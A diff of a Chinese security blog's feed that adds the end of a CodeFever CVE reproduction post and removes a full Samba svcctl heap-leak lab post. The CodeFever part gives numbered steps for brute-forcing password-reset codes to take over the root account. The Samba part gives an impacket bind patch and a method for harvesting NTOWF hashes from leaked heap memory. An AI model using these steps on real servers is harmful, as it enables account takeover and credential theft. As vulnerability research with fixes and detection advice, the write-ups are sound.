+<li><strong>官方镜像实例</strong>：用默认 session.key 生成 608 字节 cookie 请求 userList 返回 200 和全站用户列表，改密后旧密码失效、新密码可登；默认 gateway.token 能过 APIAuth 进入 handler</li>
+<li><strong>默认占位符实例（5045eab，端口 18003）</strong>：保留模板占位符的 env.yaml 上，session.key 伪造和 gateway.token 两条路径均复验通过</li>
+<li><strong>最小 mock（原版 TOTP.php）</strong>：未知邮箱返回 code 4，错码返回 code 8，第 1 条候选命中 code 0，改密返回 0 并成功登录</li>
+<li><strong>PHP 7.4 函数级测试</strong>：实跑原版 TOTP.php，2,000 个样本 mod 4 全为 0，21/21 与 Python 实现一致</li>
+<li><strong>随机盐靶场（ <code>php -S</code>  单进程）</strong>：逐次 POST，第 17,292 次命中，耗时 60.23 秒，速率 287 req/s</li>
+<li><strong>随机盐靶场（10 轮打乱顺序）</strong>：中位 6,668 次（12.1 s）、平均 10,821 次（19.1 s）、最坏 33,655 次（58.6 s），吞吐 568 req/s</li>
+<li><strong>Python 独立复刻（模拟 64 位回绕）</strong>：3,000 个时间戳全部  <code>%4==0</code> ，去重后 2,986 个，21/21 与 PHP 输出一致</li>
+</ul>
+<p>需要补充说明两点：第一套完整实例的  <code>env.yaml</code>  里把  <code>session.key</code>  改成了随机值，所以用默认 key 解真实 cookie 得到的是乱码；随后在保留默认占位符的 5045eab 实例（端口 18003）上补做了完整验证，两条链都通过了。另外在随机盐测试里，10 轮中位 6,668 次、平均 10,821 次（568 req/s，约 19 秒），以及  <code>php -S</code>  单进程单轮的 17,292 次（60.23 秒，287 req/s），都落在理论期望 11,905 次附近。</p>
+<h2 id="受影响的部署范围"><a class="anchor" href="#受影响的部署范围">#</a> 受影响的部署范围</h2>
+<p>CodeFever Community 是开源的 Git 托管平台（PHP + CodeIgniter，支持 Docker 一键部署， <code>pgyer/codefever-community-lite</code> ）。按 README 的 docker-compose 启动后如果不修改  <code>env.yaml</code> ，就会落入默认配置状态， <code>install.sh</code>  末尾的四条 echo 是唯一的提醒。默认只暴露 web 80 和 ssh 22 两个端口，上述所有路径从 web 端口就能触发，不需要碰 22。</p>
+<h2 id="公开资料里没提到的部分"><a class="anchor" href="#公开资料里没提到的部分">#</a> 公开资料里没提到的部分</h2>
+<p>整理时搜了一圈公开信息，外网目前只有 GHSA-gx24-chx3-86w3、NVD，以及 securityonline、stackflag、cve.now、thehackerwire、tldrdailynews 和 <span class="exturl" data-url="aHR0cDovL2tyaXB0YS5iaXo=">kripta.biz</span> 等聚合站的转述（多数读起来像自动摘要）；GitHub 代码搜索没看到 160227 的 PoC，先知和 FreeBuf 也暂时没有相关文章。</p>
+<p>另外有两条容易混淆的问题需要区分开：同一项目的 GHSA-gm6r-qvxv-8vf6（commit  <code>2c86ec4</code>  之前的 OS command injection）是另一个漏洞；CodeIgniter URI sanitizer 相关的任意文件读取 gist 也和这里无关。</p>
+<p>本文补充的实测内容主要集中在默认  <code>session.key</code>  伪造（含 608 / 668 / 876 三种长度复刻）、默认  <code>gateway.token</code>  访问内部接口、admin 管理 API 的接管方式、 <code>config.yaml</code>  写盘边界，以及各处命令执行点的核对结果。</p>
+<h2 id="复现步骤与常见坑"><a class="anchor" href="#复现步骤与常见坑">#</a> 复现步骤与常见坑</h2>
+<ol>
+<li>起 5045eab 的 CodeFever 镜像，按默认  <code>env.yaml</code> （不改  <code>totp.salt</code> ）。</li>
+<li>写脚本算 21 个候选码： <code>hashInput = sha256(md5(email) . md5(salt))</code> ， <code>genTotp</code>  照抄上面的  <code>&lt;&lt; 2</code>  循环， <code>trimTotp</code>  取  <code>% 10^6</code>  补零；窗口 -10..+10。</li>
+<li>循环  <code>POST /user/resetPassword</code> （form-urlencoded： <code>email=root@codefever.cn&amp;emailCode=&lt;候选&gt;</code> ），看  <code>code</code> ：4 = 账号不存在，8 = 码错，0 = 命中并拿  <code>redirect</code>  里的  <code>key</code> 。</li>
+<li><code>POST /user/resetPassword</code> ： <code>mode=reset&amp;key=&lt;key&gt;&amp;password=&lt;新密码&gt;</code>  → code 0。</li>
+<li><code>POST /user/login</code> ： <code>email=root@codefever.cn&amp;password=&lt;新密码&gt;</code>  → 登录成功； <code>POST /api/admin/userList</code> （带  <code>Accept: application/json</code> 、 <code>Content-Type: application/json</code> 、 <code>Codefever-End-Env: codefever-app</code> ）→ 200。</li>
+</ol>
+<p>排查时容易踩的坑：</p>
+<ul>
+<li><code>/api/*</code>  的 POST 除了  <code>Codefever-End-Env: codefever-app</code> ，还要  <code>Accept: application/json</code>  和  <code>Content-Type: application/json</code> ，少一个就返回 403。</li>
+<li><code>/user/resetPassword</code>  和  <code>/user/login</code>  是 form-urlencoded，不是 JSON。</li>
+<li>cookie 名是  <code>codefever_community</code> ，不是 CI 默认的  <code>ci_session</code> 。</li>
+<li>第一套完整实例里  <code>session.key</code>  被换成了随机值，拿默认 key 生成的 cookie 会直接 403。这说明伪造链的前提确实是「没改默认占位符」。</li>
+<li>内部接口是 GET + JSON body（ <code>hooks</code>  是 POST + JSON body）。</li>
+<li>走 CF 隧道测出来的速率（2.4 req/s）没有参考价值，测改盐爆破耗时要在 localhost 上跑。</li>
+</ul>
+<h2 id="排查与修复建议"><a class="anchor" href="#排查与修复建议">#</a> 排查与修复建议</h2>
+<ul>
+<li>升级到 21078db 之后的版本（PR #240）。</li>
+<li>检查  <code>env.yaml</code> ： <code>session.key</code> 、 <code>gateway.token</code> 、 <code>totp.salt</code>  只要还是  <code>env.template.yaml</code>  里的占位符（ <code>&lt;session_key&gt;</code> 、 <code>&lt;codefever_community_api_token&gt;</code> 、 <code>&lt;totp_salt_for_codefever&gt;</code> ），就等于没配置过。</li>
+<li>日志里筛查  <code>resetPassword</code>  连续出现的 4/8 响应，21 次以内的密集重试很可能是这条重置链。</li>
+<li>在 nginx 里把  <code>/apiv1/internal/*</code>  限制为仅 127.0.0.1 可访问，至少确认  <code>gateway.token</code>  已经替换成随机值。</li>
+</ul>
+<h2 id="时间线与测试环境"><a class="anchor" href="#时间线与测试环境">#</a> 时间线与测试环境</h2>
+<p>12-25 17:07（+0800）PR #240 合并（ <code>21078db</code> ）；12-27 凌晨 03:00 开始分析，03:10 得出 PHP 7.4 下的 TOTP 分布数据，03:40 完成源码核对和最小 mock 验证，04:00 在完整实例上跑通重置链（51 ms），04:10 在另一套独立环境复现成功（0.43 s），04:20 在官方镜像上验证 session 伪造与 gateway.token，04:40 在 5045eab 默认配置实例上确认三条链全部可稳定复现。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798316190469-zhtga-cf_fig3_timeline.png?v=10" alt="实测时间线：完整实例上 51 ms 从 code 4 走到 admin API" /></p>
+<p>环境：Debian 13 / PHP 7.4 与 PHP 8.4 各一套、MySQL、Docker；CodeFever 5045eab（漏洞版）与 21078db（修复版）。</p>
+<h2 id="顺带记录的几处实现细节"><a class="anchor" href="#顺带记录的几处实现细节">#</a> 顺带记录的几处实现细节</h2>
+<ul>
+<li><code>TOTP_REFRESH_INTERVAL</code>  是 30 秒，不要和「码值是 4 的倍数」看混成 4 分钟。</li>
+<li>码的比较是  <code>===</code>  严格字符串比较， <code>trimTotp</code>  用  <code>sprintf(&quot;%'.06u&quot;)</code>  补零，像  <code>532072</code>  或带前导零的码都要原样传。</li>
+<li>TOTP 的输入取自 POST 里的 email 字符串，必须和库里的  <code>u_email</code>  完全一致。</li>
+<li><code>resetPassword</code>  的 GET 分支会对  <code>key</code>  做  <code>^[0-9a-f]&#123;32&#125;$</code>  校验，但 POST 的  <code>mode=reset</code>  分支没做校验，直接  <code>session_get($key)</code> 。</li>
+<li><code>session_set()</code>  用的是 PHP 原生  <code>session_start()</code>  的  <code>$_SESSION</code> ，和 CI 的 cookie session 互不相干，所以伪造 cookie 和重置链互不影响。</li>
+<li><code>admin/config_post</code>  的  <code>yaml_emit_file</code>  会重写整个 config.yaml，其它键通过 array_merge 保留。</li>
+<li>内部接口是 GET + JSON body： <code>/apiv1/internal/authSSH</code> 、 <code>authHTTP</code> 、 <code>searchPublicKey</code>  都是  <code>_get</code>  方法，参数却从 JSON body 解析； <code>hooks</code>  是 POST，同样传 JSON body。</li>
+<li>默认占位符实例里  <code>session.key</code>  一旦换成随机值，拿默认 key 解密出来的 cookie 就是乱码，伪造 cookie 的前提始终是没改过  <code>env.yaml</code> 。</li>
+</ul>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>CVE-2026-160227</tag>
+        <tag>CodeFever</tag>
+        <tag>TOTP</tag>
+        <tag>session</tag>
       </tags>
   </entry>
   <entry>
@@ -5288,253 +5288,6 @@
       </tags>
   </entry>
   <entry>
-    <title>排查 Samba CVE-2026-125632 堆越界读与 rpcd_classic 调度</title>
-    <url>/2026/12/22/samba-cve-2026-125632-svcctl-heap-lab/</url>
-    <content><![CDATA[<h2 id="漏洞背景与对照环境"><a class="anchor" href="#漏洞背景与对照环境">#</a> 漏洞背景与对照环境</h2>
-<p>12 月 17 日 Samba 的月度安全更新修了 15 个漏洞，其中关注度最高的是 CVE-2026-125632（CVSS 9.8）：匿名连接  <code>IPC$</code> 、打开  <code>svcctl</code>  管道并对任意服务发送  <code>QueryServiceStatusEx</code> ，就能从以 root 运行的  <code>rpcd_classic</code>  进程堆里读回最多 8 KiB 数据，影响 3.4.0 到 4.25.3。这里没有直接复用公开 PoC，而是自己写了个最小客户端，在仅绑定 loopback 的 netns 中对照运行 Debian 13 的两个打包版本（漏洞版  <code>4.22.11+dfsg-0+deb13u1</code>  与修复版  <code>u3</code> ），完整测了一遍  <code>offered</code>  边界、worker 调度和泄露窗口。</p>
-<p>下文数据均来自这套实验环境的真实输出。发送相同的  <code>offered=8192, info_level=0, service=Spooler</code>  请求时，u1 连续三次返回的响应在结构体后都有 5090~5095 个非零字节（ <code>VERDICT LEAK</code> ）；u3 两次测试均为 0 个非零字节（ <code>VERDICT ZEROED</code> ）。过程中还遇到了三处公开分析里较少提及的细节。</p>
-<a id="more"></a>
-<h2 id="根因是输出指针替换后未更新长度"><a class="anchor" href="#根因是输出指针替换后未更新长度">#</a> 根因是输出指针替换后未更新长度</h2>
-<p>对比两个版本的  <code>_svcctl_QueryServiceStatusEx()</code>  就能看清问题，前面是 4.22.11，后面是 4.25.4：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* source3/rpc_server/svcctl/srv_svcctl_nt.c  ——  4.22.11 漏洞版 */</span></span><br><span class="line"><span class="class"><span class="keyword">struct</span> <span class="title">SERVICE_STATUS_PROCESS</span> <span class="title">svc_stat_proc</span>;</span>      <span class="comment">/* 没清零 */</span></span><br><span class="line">DATA_BLOB blob;</span><br><span class="line">...</span><br><span class="line">ndr_push_struct_blob(&amp;blob, p-&gt;mem_ctx, &amp;svc_stat_proc,</span><br><span class="line">                     (<span class="keyword">ndr_push_flags_fn_t</span>)ndr_push_SERVICE_STATUS_PROCESS);</span><br><span class="line">                                              <span class="comment">/* blob.length == 36 */</span></span><br><span class="line">r-&gt;out.buffer = blob.data;                    <span class="comment">/* ← 指针整个被换掉 */</span></span><br><span class="line">buffer_size = <span class="keyword">sizeof</span>(struct SERVICE_STATUS_PROCESS);   <span class="comment">/* 36 */</span></span><br><span class="line">...</span><br><span class="line">buffer_size += buffer_size % <span class="number">4</span>;</span><br><span class="line">*r-&gt;out.needed = (buffer_size &gt; r-&gt;in.offered) ? buffer_size : r-&gt;in.offered;</span><br><span class="line"><span class="keyword">if</span> (buffer_size &gt; r-&gt;in.offered) <span class="keyword">return</span> WERR_INSUFFICIENT_BUFFER;</span><br><span class="line"><span class="keyword">return</span> WERR_OK;</span><br></pre></td></tr></table></figure>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* 4.25.4 修复版 —— 关键的几行 */</span></span><br><span class="line">DATA_BLOB blob = &#123;&#125;;</span><br><span class="line"><span class="class"><span class="keyword">struct</span> <span class="title">SERVICE_STATUS_PROCESS</span> <span class="title">svc_stat_proc</span> = &#123;</span>&#125;;</span><br><span class="line">...</span><br><span class="line">buffer_size = blob.length;</span><br><span class="line">*r-&gt;out.needed = (buffer_size &gt; r-&gt;in.offered) ? buffer_size : r-&gt;in.offered;</span><br><span class="line"><span class="keyword">if</span> (buffer_size &gt; r-&gt;in.offered) <span class="keyword">return</span> WERR_INSUFFICIENT_BUFFER;</span><br><span class="line"><span class="keyword">if</span> (blob.length &gt; r-&gt;in.offered) <span class="keyword">return</span> WERR_INSUFFICIENT_BUFFER;</span><br><span class="line"><span class="built_in">memcpy</span>(r-&gt;out.buffer, blob.data, blob.length);</span><br><span class="line">data_blob_free(&amp;blob);</span><br></pre></td></tr></table></figure>
-<p>关键逻辑可以拆成三步理解：</p>
-<ol>
-<li>自动生成的 NDR 服务端 stub 在调用 handler 前，已经按  <code>r-&gt;in.offered</code>  分配并清零了  <code>r-&gt;out.buffer</code> （后面有实验可以佐证）。</li>
-<li>handler 把  <code>r-&gt;out.buffer</code>  从 8192 字节的大缓冲改指为 36 字节的 NDR blob，同时把  <code>*r-&gt;out.needed</code>  设为  <code>max(36, offered) = offered</code> 。</li>
-<li>序列化回包时，marshaller 按  <code>needed</code>  从  <code>r-&gt;out.buffer</code>  读取  <code>offered</code>  字节。前 36 字节是正常结构数据，后面 8156 字节直接读自该 blob 后方的堆内存。</li>
-</ol>
-<p>问题根源在于指针换成了更小的缓冲区，回包长度却沿用了原来的数值，本质上是指针与长度脱钩。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976755844-dg089-blog_4hao_fig1_pointer_swap.png?v=2" alt="svcctl QueryServiceStatusEx 指针替换导致 8156 字节越界读" /></p>
-<h2 id="offered-长度边界测试"><a class="anchor" href="#offered-长度边界测试">#</a> offered 长度边界测试</h2>
-<p>为了观察不同长度下的泄露情况，把  <code>offered</code>  从 0 扫到 9000，统计每个尺寸下 36 字节之后的非零字节数（Spooler 与 NETLOGON 两个服务趋势一致）：</p>
-<table>
-<thead>
-<tr>
-<th style="text-align:right">offered</th>
-<th style="text-align:right">返回长度</th>
-<th>werr</th>
-<th style="text-align:right">36 B 之后非零字节（Spooler）</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td style="text-align:right">0 / 1 / 35</td>
-<td style="text-align:right">0 / 1 / 35</td>
-<td>0x7a WERR_INSUFFICIENT_BUFFER</td>
-<td style="text-align:right">0</td>
-</tr>
-<tr>
-<td style="text-align:right">36</td>
-<td style="text-align:right">36</td>
-<td>0</td>
-<td style="text-align:right">0</td>
-</tr>
-<tr>
-<td style="text-align:right">37</td>
-<td style="text-align:right">37</td>
-<td>0</td>
-<td style="text-align:right">0</td>
-</tr>
-<tr>
-<td style="text-align:right">40</td>
-<td style="text-align:right">40</td>
-<td>0</td>
-<td style="text-align:right">1</td>
-</tr>
-<tr>
-<td style="text-align:right">44</td>
-<td style="text-align:right">44</td>
-<td>0</td>
-<td style="text-align:right">2</td>
-</tr>
-<tr>
-<td style="text-align:right">48</td>
-<td style="text-align:right">48</td>
-<td>0</td>
-<td style="text-align:right">4</td>
-</tr>
-<tr>
-<td style="text-align:right">64</td>
-<td style="text-align:right">64</td>
-<td>0</td>
-<td style="text-align:right">10</td>
-</tr>
-<tr>
-<td style="text-align:right">128</td>
-<td style="text-align:right">128</td>
-<td>0</td>
-<td style="text-align:right">15</td>
-</tr>
-<tr>
-<td style="text-align:right">256</td>
-<td style="text-align:right">256</td>
-<td>0</td>
-<td style="text-align:right">38</td>
-</tr>
-<tr>
-<td style="text-align:right">512</td>
-<td style="text-align:right">512</td>
-<td>0</td>
-<td style="text-align:right">258</td>
-</tr>
-<tr>
-<td style="text-align:right">1024</td>
-<td style="text-align:right">1024</td>
-<td>0</td>
-<td style="text-align:right">737</td>
-</tr>
-<tr>
-<td style="text-align:right">2048</td>
-<td style="text-align:right">2048</td>
-<td>0</td>
-<td style="text-align:right">343</td>
-</tr>
-<tr>
-<td style="text-align:right">4096</td>
-<td style="text-align:right">4096</td>
-<td>0</td>
-<td style="text-align:right">597</td>
-</tr>
-<tr>
-<td style="text-align:right">8192</td>
-<td style="text-align:right">8192</td>
-<td>0</td>
-<td style="text-align:right">599</td>
-</tr>
-<tr>
-<td style="text-align:right">8193</td>
-<td style="text-align:right">—</td>
-<td>rpc_x_bad_stub_data</td>
-<td style="text-align:right">—</td>
-</tr>
-<tr>
-<td style="text-align:right">9000</td>
-<td style="text-align:right">—</td>
-<td>rpc_x_bad_stub_data</td>
-<td style="text-align:right">—</td>
-</tr>
-</tbody>
-</table>
-<p>（非零字节数随每次采样会波动，整体趋势稳定；例如 u1 首轮连跑三次为 5095 / 5090 / 5090，上表来自另一轮采样。）</p>
-<p>从表里可以得到三个实用结论：</p>
-<ul>
-<li>长度上限是 8192。IDL 中的  <code>[range(0,8192)]</code>  校验会直接拒绝 8193。</li>
-<li>首个泄露字节固定出现在回包偏移 39 而不是 36。36 字节结构体后还有 3 个字节的 talloc 对齐空隙，再往后才是相邻 chunk 的元数据。</li>
-<li><code>offered=37</code>  时尾部恒为 0。如果验证脚本只探测「36+1」字节，在漏洞版上拿到的结果会和修复版一模一样，导致漏报。确认漏洞时至少要把  <code>offered</code>  设到 40，想看完整堆内存则直接用 8192。</li>
-</ul>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976760225-mmuia-blog_4hao_fig2_offered_bound.png?v=2" alt="offered 边界测试条形图" /></p>
-<h2 id="rpcd_classic-多进程与-assoc_group-绑定"><a class="anchor" href="#rpcd_classic-多进程与-assoc_group-绑定">#</a> rpcd_classic 多进程与 assoc_group 绑定</h2>
-<p><code>svcctl</code>  RPC 并不在  <code>smbd</code>  进程内直接处理， <code>samba-dcerpcd</code>  会把管道请求转发给远端的  <code>rpcd_classic</code>  worker。worker 以 root 身份运行，默认会拉起多个进程；在这套实验环境里（ <code>worker-group=1</code> ）共启动了 5 个， <code>worker-index</code>  为 0~4。</p>
-<p><code>SERVICE_STATUS_PROCESS</code>  结构体自带  <code>process_id</code>  字段（offset 28），handler 里填入的是  <code>svc_stat_proc.process_id = getpid()</code> 。因此每条回包都直接标明了是哪个 worker 处理的：</p>
-<table>
-<thead>
-<tr>
-<th>连接</th>
-<th>assoc_group</th>
-<th style="text-align:right">泄露里的 pid</th>
-<th style="text-align:right">worker-index</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>conn0</td>
-<td>0xa610</td>
-<td style="text-align:right">739535</td>
-<td style="text-align:right">0</td>
-</tr>
-<tr>
-<td>conn1</td>
-<td>0x14d3b</td>
-<td style="text-align:right">739621</td>
-<td style="text-align:right">1</td>
-</tr>
-<tr>
-<td>conn2</td>
-<td>0x27014</td>
-<td style="text-align:right">739624</td>
-<td style="text-align:right">2</td>
-</tr>
-<tr>
-<td>conn3</td>
-<td>0x3da01</td>
-<td style="text-align:right">739627</td>
-<td style="text-align:right">3</td>
-</tr>
-<tr>
-<td>conn4</td>
-<td>0x48901</td>
-<td style="text-align:right">739630</td>
-<td style="text-align:right">4</td>
-</tr>
-<tr>
-<td>conn5</td>
-<td>0xc429</td>
-<td style="text-align:right">739535</td>
-<td style="text-align:right">0</td>
-</tr>
-</tbody>
-</table>
-<p>6 条连接分布到 5 个 worker，第 6 条轮询回到 worker0。DCE/RPC bind 报文中带有一个  <code>assoc_group</code>  字段，相同 association group 的请求会被  <code>dcerpcd</code>  路由到同一个 worker。只要在新连接的 bind 里填入已有连接的  <code>assoc_group</code> ，两条连接就会共用同一份进程堆。实际验证时， <code>conn1</code>  的 group 为  <code>0xff94</code> ，新建连接强行指定  <code>0xff94</code>  后拿到的 PID 同样是  <code>743839</code> 。</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 让 bind 带上指定的 assoc_group（impacket 默认填 0，填 0 就等 dcerpcd 随便分）</span></span><br><span class="line"><span class="keyword">import</span> impacket.dcerpc.v5.rpcrt <span class="keyword">as</span> rpcrt</span><br><span class="line"></span><br><span class="line">_OrigBind = rpcrt.MSRPCBind</span><br><span class="line"></span><br><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">_Bind</span>(<span class="params">_OrigBind</span>):</span></span><br><span class="line">    <span class="function"><span class="keyword">def</span> <span class="title">__init__</span>(<span class="params">self, data=None, alignment=<span class="number">0</span></span>):</span></span><br><span class="line">        super().__init__(data, alignment)</span><br><span class="line">        <span class="keyword">if</span> data <span class="keyword">is</span> <span class="literal">None</span> <span class="keyword">and</span> FORCE_GROUP:      <span class="comment"># 想钉的 assoc_group</span></span><br><span class="line">            self[<span class="string">&quot;assoc_group&quot;</span>] = FORCE_GROUP</span><br><span class="line"></span><br><span class="line">rpcrt.MSRPCBind = _Bind</span><br></pre></td></tr></table></figure>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976765525-ec613-blog_4hao_fig3_workers_marke.png?v=2" alt="5 个 rpcd_classic worker 与 assoc_group 绑定" /></p>
-<h2 id="复现过程中的三个补充观察"><a class="anchor" href="#复现过程中的三个补充观察">#</a> 复现过程中的三个补充观察</h2>
-<h3 id="跨客户端请求的数据残留"><a class="anchor" href="#跨客户端请求的数据残留">#</a> 跨客户端请求的数据残留</h3>
-<p>官方公告只提到回包可能包含其他客户端的会话数据，这里做了一组受控测试来确认残留规律：客户端 A 建立匿名连接用于读取泄露，客户端 B 通过  <code>assoc_group</code>  绑定到同一个 worker，然后只用不存在的长服务名  <code>MARKER_LEAK_9f3c2a</code>  调用一次  <code>OpenServiceW</code> （会返回  <code>ERROR_SERVICE_DOES_NOT_EXIST</code> ）。随后 A 连续发送 12 次查询：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">iter 0   nz 1933   utf16 132</span><br><span class="line">iter 1   nz 1930   utf16 132</span><br><span class="line">iter 2   nz 1950   utf16 132</span><br><span class="line">...</span><br><span class="line">iter 11  nz 1219   utf16 132</span><br></pre></td></tr></table></figure>
-<p>12 次响应全部在偏移 132 处读到了 B 传入的服务名（UTF-16LE）。在不同轮次或不同 worker 上，这个偏移会有所漂移（有一次是在第 4 次请求后以 ASCII 形态出现在偏移 4770），说明泄露窗口对应的是  <code>p-&gt;mem_ctx</code>  这个 talloc pool 被上一条请求复用后留下的残片。</p>
-<p>在这个 8192 字节回包里，还能找到 107 个 8 字节对齐的指针： <code>0x55</code> / <code>0x56</code> / <code>0x57</code>  开头指向堆区， <code>0x7f</code>  开头指向  <code>libndr</code>  等共享库，足以泄露进程地址布局。另外也出现了整段  <code>/etc/passwd</code>  内容，推测来自  <code>getpwnam</code>  使用过的缓冲区。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976770314-3s01g-blog_4hao_fig4_leak_contents.png?v=2" alt="一个 8192 字节回包里能读到什么" /></p>
-<h3 id="只绑定单个-assoc_group-时为何没读到-ntowf"><a class="anchor" href="#只绑定单个-assoc_group-时为何没读到-ntowf">#</a> 只绑定单个 assoc_group 时为何没读到 NTOWF</h3>
-<p>公开 PoC 中常见的一种做法是先用错误口令对目标账号发起一次 NTLM RPC bind，认证路径会把账号的 NTOWF 读入 worker 堆，随后再通过越界读在回包中检索。按此步骤先行计算  <code>u1</code>  的 NTOWF（取前 4 字节  <code>0xdc901b4d</code>  做精确比对），绑定在单个  <code>assoc_group</code>  上执行 25 次错口令 NTLM bind，每次后连续发送 3 条查询，结果 75 条回包都没有出现这 16 字节。</p>
-<p>这个零命中只受限于单 worker 采样窗口：25 次触发和紧随其后的 3 次读取全集中在同一个  <code>assoc_group</code>  下，仅覆盖了单个  <code>rpcd_classic</code>  进程。把采样改为跨 worker 轮询后，问题就能复现：将 3 条连接通过  <code>assoc_group</code>  分别绑到 3 个不同的  <code>rpcd_classic</code>  worker 并轮询读取，在第 0~3 轮就抓到了 NTOWF，三次出现偏移分别为 2099、5651、7299。</p>
-<p>这说明「错误口令 NTLM bind → NTOWF 进入 worker 堆 → svcctl 越界读带出」在 4.22.11 上是可行的。如果在 Debian 13 上复现时遇到 0 命中，可以先确认触发与读取连接是否覆盖了同一个 worker，避免把采样遗漏误判为已修复。</p>
-<p>另外顺便测试了两个变体方向：</p>
-<ul>
-<li>将  <code>info_level</code>  改为 1、2 或  <code>0xffffffff</code>  时，服务端返回  <code>WERR_INVALID_LEVEL</code> （0x7c），8192 字节回包全零。这也侧面印证了 stub 预分配的缓冲区原本就是由  <code>talloc_zero</code>  清零的。</li>
-<li>尝试读取其他客户端的  <code>session_key</code> ：在  <code>u2</code>  完成 NTLM bind 后检索其 16 字节 session key（ <code>57676b76536b453873345353306d7377</code> ），30 条回包全部 0 命中。而且  <code>u2</code>  接入后首条回包的非零字节从 4000+ 骤降到 37，表明认证路径会重置这块 pool，需要切换其他时序窗口。</li>
-</ul>
-<h3 id="高日志级别下-ndr-打印会触发段错误"><a class="anchor" href="#高日志级别下-ndr-打印会触发段错误">#</a> 高日志级别下 NDR 打印会触发段错误</h3>
-<p>这是排查其他问题时的意外发现：把  <code>smb.conf</code>  的  <code>log level</code>  调到 10 后连续发送十几次  <code>offered=8192</code>  的请求，其中一个  <code>rpcd_classic</code>  进程直接崩溃退出：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">rpcd_classic[739535]: INTERNAL ERROR: Signal 11: Segmentation fault in rpcd_classic pid 739535 (4.22.11-Debian-4.22.11+dfsg-0+deb13u1)</span><br><span class="line">BACKTRACE: 24 stack frames</span><br><span class="line">  #4 libndr.so.6(ndr_print_array_uint8+0xb2)</span><br><span class="line">  #5 libndr-standard.so.0(ndr_print_svcctl_QueryServiceStatusEx+0x12d)</span><br><span class="line">  #6 libndr.so.6(ndr_print_function_debug+0x68)</span><br><span class="line">  #7 rpcd_classic(svcctl__op_reply+0x2e10)</span><br></pre></td></tr></table></figure>
-<p>原因是服务端 stub 在序列化回包前会按日志级别调用  <code>ndr_print_*</code>  打印输出结构。它会按照  <code>needed</code> （8192）去遍历只有 36 字节的 blob，越过映射边界触发段错误。回退到  <code>log level</code>  0/1/2/3 后各发送 5 次 8192 请求均未崩溃，说明这是高日志级别下才有的额外影响；不过一旦进程 SIGSEGV，挂载在该 worker 上的其他客户端连接也会一并中断。生产环境中不要长期开启  <code>log level 10</code> 。</p>
-<h2 id="修复版本与自查方法"><a class="anchor" href="#修复版本与自查方法">#</a> 修复版本与自查方法</h2>
-<p>上游修复版本为 Samba 4.25.4 / 4.24.11 / 4.23.15，Debian 已回移至  <code>4.22.11+dfsg-0+deb13u3</code> （全矩阵复测均为 0 泄露）。补丁核心改动是将  <code>buffer_size</code>  设为  <code>blob.length</code> ，补上  <code>blob.length &gt; r-&gt;in.offered</code>  校验，再将 blob 通过  <code>memcpy</code>  拷贝进 stub 预先分配好的缓冲区，并补全  <code>svc_stat_proc = &#123;&#125;</code>  初始化。</p>
-<div class="note warning">
-<p><strong>缓解与自查</strong></p>
-<ul>
-<li>若暂无法升级，设置  <code>restrict anonymous = 2</code>  可阻断匿名访问入口（匿名打印和匿名共享会同时受影响），官方公告也给出了相同建议。</li>
-<li>自查不要只发送  <code>offered=36</code>  的请求，该长度在漏洞版上同样返回全零；建议至少看到  <code>offered=40</code>  出现非零字节才作判断，最稳妥的是直接使用  <code>8192</code>  检查尾部非零数据。</li>
-<li>在默认日志级别下，匿名  <code>svcctl</code>  查询基本不留记录（ <code>log level</code>  0~3 测试时均无相关日志）。如需审计，应启用  <code>full_audit</code>  或抓包监控  <code>IPC$</code>  上的匿名会话。</li>
-</ul>
-</div>
-<div class="note info">
-<p><strong>复现步骤</strong></p>
-<ol>
-<li>准备一台 Debian 13 虚拟机并安装  <code>samba 4.22.11+dfsg-0+deb13u1</code> （先停止系统自带的 smbd/nmbd/winbind）。</li>
-<li>执行  <code>ip netns add sambalab</code>  将 smbd 隔离进 netns，配置  <code>interfaces = lo</code>  与  <code>bind interfaces only = yes</code> ，避免暴露到外部网卡。</li>
-<li>在  <code>smb.conf</code>  中设置  <code>security = user</code> 、 <code>map to guest = bad user</code> 、 <code>restrict anonymous = 0</code> 、 <code>load printers = no</code> 。</li>
-<li>启动 smbd 前执行  <code>cd /tmp &amp;&amp; TMPDIR=/tmp</code> （原因见下文环境问题第一条）。</li>
-<li>在 impacket 虚拟环境中：匿名连接  <code>\pipe\svcctl</code> ，依次调用  <code>hROpenSCManagerW(dwDesiredAccess=SC_MANAGER_CONNECT)</code> 、 <code>hROpenServiceW(&quot;Spooler&quot;, SERVICE_QUERY_STATUS)</code> 、 <code>RQueryServiceStatusEx(info_level=0, cbBufSize=8192)</code> ，再解出 4 字节 NDR 长度与缓冲区内容。</li>
-</ol>
-</div>
-<h2 id="搭建实验环境遇到的问题"><a class="anchor" href="#搭建实验环境遇到的问题">#</a> 搭建实验环境遇到的问题</h2>
-<p><strong>匿名打开 IPC$ 返回 STATUS_ACCESS_DENIED。</strong> 日志已经打印  <code>Successful AuthZ: [SMB2,NTLMSSP] user [NT AUTHORITY]\[ANONYMOUS LOGON] [S-1-5-7]</code> ，连接却依然报  <code>0xc0000022</code> 。查阅  <code>loadparm.c</code>  后发现  <code>lp_add_ipc()</code>  把  <code>IPC$</code>  的路径设成了  <code>tmpdir()</code> ；当时 shell 的  <code>TMPDIR</code>  指向一个  <code>nobody(65534)</code>  无权限进入的目录，导致  <code>vfs_ChDir</code>  失败并拒绝连接。启动 smbd 前加上  <code>cd /tmp &amp;&amp; TMPDIR=/tmp</code>  后恢复正常。</p>
